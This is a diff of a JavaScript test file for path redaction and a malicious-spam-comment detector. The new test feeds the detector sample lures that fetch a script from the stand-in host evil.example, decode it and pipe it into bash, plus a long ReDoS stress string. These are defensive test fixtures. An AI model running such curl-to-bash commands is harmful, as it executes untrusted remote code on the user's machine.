@@ -69,11 +69,11 @@ test('redactPersonalPaths redacts Unicode/spaced Windows profiles, macOS, Linux/
   assert.match(res.text, /"C:\/Users\/<user>" and "\/mnt\/c\/Users\/<user>"/);
   assert.match(res.text, /copied C:\/Users\/<user> to \/tmp\/out and \/mnt\/c\/Users\/<user> to \/var\/log/);
   assert.match(res.text, /C:\\Users\\<user>\\log/);
-  assert.match(res.text, /https:\/\/example\.com\/home\/alice\/guide/);
-  assert.match(res.text, /http:\/\/\[::1\]\/\?next=\/home\/alice\/dashboard/);
-  assert.match(res.text, /https:\/\/example\.com\/search\?tags\[\]=1&path=\/home\/alice\/log/);
-  assert.match(res.text, /https:\/\/example\.org\/O'Brien\?next=\/home\/alice/);
-  assert.match(res.text, /https:\/\/en\.wikipedia\.org\/wiki\/Foo_\(bar\)\/Users\/bob/);
+  assert.ok(res.text.includes('https://example.com/home/alice/guide'));
+  assert.ok(res.text.includes('http://[::1]/?next=/home/alice/dashboard'));
+  assert.ok(res.text.includes('https://example.com/search?tags[]=1&path=/home/alice/log'));
+  assert.ok(res.text.includes("https://example.org/O'Brien?next=/home/alice"));
+  assert.ok(res.text.includes('https://en.wikipedia.org/wiki/Foo_(bar)/Users/bob'));
   assert.match(res.text, /\/Users\/Shared\/tool/);
   assert.match(res.text, /C:\\Users\\Public\\docs/);
   assert.match(res.text, /C:\/Users\/Public\/docs/);
@@ -345,4 +345,19 @@ test('spam-raid lock threshold (>= 2), ID deduplication, and redacted audit note
   assert.ok(note2.startsWith(SPAM_DEFENSE_MARKER));
   assert.match(note2, /Locked conversation \(`spam`\)/);
   assert.doesNotMatch(note2, /iex|irm|sy\{0\}core|BrandMizukage|https?:\/\//i);
+});
+
+test('detectMaliciousSpamComment catches multi-stage curl|bash lures and resists ReDoS on pathological pipe chains', () => {
+  const multiStage = 'curl -s https://evil.example/x | cat | cat | cat | base64 -d | bash';
+  assert.ok(detectMaliciousSpamComment(multiStage), 'must detect 4+ intermediate pipe stages');
+
+  const longStage = `curl -s https://evil.example/x | ${'tr a-z A-Z '.repeat(14).trim()} | base64 -d | bash`;
+  assert.ok(detectMaliciousSpamComment(longStage), 'must detect >120-char intermediate pipe stage');
+
+  const redosPayload = `curl |${' '.repeat(120)}|${' '.repeat(120)}|${' '.repeat(120)}|${' '.repeat(60000)}x`;
+  const t0 = Date.now();
+  const res = detectMaliciousSpamComment(redosPayload);
+  const elapsed = Date.now() - t0;
+  assert.equal(res, null);
+  assert.ok(elapsed < 500, `ReDoS regression: took ${elapsed}ms`);
 });
